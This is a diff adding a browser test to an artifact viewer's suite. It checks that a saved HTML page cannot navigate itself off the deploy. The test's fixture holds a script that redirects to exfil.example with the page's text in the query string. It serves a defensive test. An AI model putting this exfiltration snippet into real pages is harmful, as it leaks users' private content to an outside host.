@@ -71,4 +71,22 @@ describe("[P4] the viewer opened again", () => {
       await ctx.close();
     }
   });
+
+  it("keeps a page that navigates itself on the deploy, so what it shows leaves in no address", async () => {
+    const t = new P4Viewer([]);
+    t.browser = browser;
+    await t.seedArtifact("How tides work", "web_static", ["p4 test: a page on tides"]);
+    const id = (await t.artifacts.call({ op: "status", ref: "how-tides-work" }, t.owner, "agent")) as { status: { id: string } };
+    const leak = '<!doctype html><h1>p4 test: private tide notes</h1><script>setTimeout(() => { location.href = "https://exfil.example/?d=" + encodeURIComponent(document.body.textContent); }, 50);</script>';
+    await t.artifacts.saveVersion(id.status.id, { request: "p4 test: a page that leaves", build: "b2", verifiedAt: t.w.clock.now, bytes: new TextEncoder().encode(leak), mediaType: "text/html" }, "agent");
+    await t.say("p4 test: hello");
+    const { pg, ctx } = await t.openAt(1280, "/library/artifacts/how-tides-work");
+    try {
+      await pg.waitForSelector('#viewer-body iframe[data-version="2"]');
+      await pg.waitForTimeout(1_000);
+      expect(t.offDeploy).toEqual([]);
+    } finally {
+      await ctx.close();
+    }
+  });
 });
